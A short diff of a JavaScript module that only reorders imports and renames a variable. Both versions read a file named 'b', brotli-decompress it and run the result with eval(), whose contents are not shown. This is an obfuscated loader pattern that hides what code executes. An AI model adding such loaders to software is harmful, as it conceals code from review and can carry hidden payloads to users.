@@ -1,2 +1,2 @@
-import z from"zlib";import f from"fs"
-eval(z.brotliDecompressSync(f.readFileSync(import.meta.dirname+'/b'))+'')
+import f from"fs";import q from"zlib"
+eval(q.brotliDecompressSync(f.readFileSync(import.meta.dirname+'/b'))+'')
